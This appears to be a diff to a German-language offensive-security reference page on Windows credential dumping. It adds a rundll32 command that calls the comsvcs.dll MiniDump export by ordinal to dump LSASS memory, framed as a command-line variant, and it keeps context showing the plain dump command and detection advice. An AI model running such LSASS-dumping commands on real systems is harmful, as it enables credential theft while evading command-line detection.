@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Du kannst diesen Prozess automatisieren mit** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Aufruf über Ordinal:** `rundll32.exe` kann denselben Export aus `comsvcs.dll` wie `#+000024` aufrufen, statt `MiniDump` anzugeben. Im beschriebenen Fall ermittelten `tasklist` und `find` die LSASS-PID. Dadurch ändert sich die Befehlszeile, nicht aber der für den LSASS-Dump erforderliche Zugriff. Die Ausgabedatei muss keine `.dmp`-Erweiterung haben.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**LSASS mit dem Task-Manager sichern**
 
 1. Klicken Sie mit der rechten Maustaste auf die Taskleiste und anschließend auf „Task-Manager“.
@@ -559,9 +565,6 @@ Das bedeutet: **Die Hardwarebindung verhindert den Export auf ein anderes Gerät
 - Bei **Chrome-Speicherabbildern** oder verdächtigen prozessübergreifenden Speicherzugriffen alarmieren.
 - Wiederholte Aufforderungen zur Eingabe der **Wiederherstellungs-PIN des Google Passwort-Managers** oder unerwartete erneute Registrierungen untersuchen.
 - Beachten, dass WebAuthn-**`signCount`** bei synchronisierten Passkeys oft nicht hilfreich ist, da der Wert konstant bleiben kann; die klassische Klonerkennung ist daher unzuverlässig.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
 - [1] [Unit 42 – Eine Untersuchung jahrelang unentdeckter Operationen gegen hochwertige Sektoren](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -582,4 +585,4 @@ Das bedeutet: **Die Hardwarebindung verhindert den Export auf ein anderes Gerät
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz – unterstützte Eingaben und Schnellstart](https://github.com/nikaiw/VMkatz)
 - [18] [0xdf – HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [19] [Unit 42 – QUIC und Covert: Neuartige HTTP/3-basierte RATs zielen auf Regierungen in Südostasien ab](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
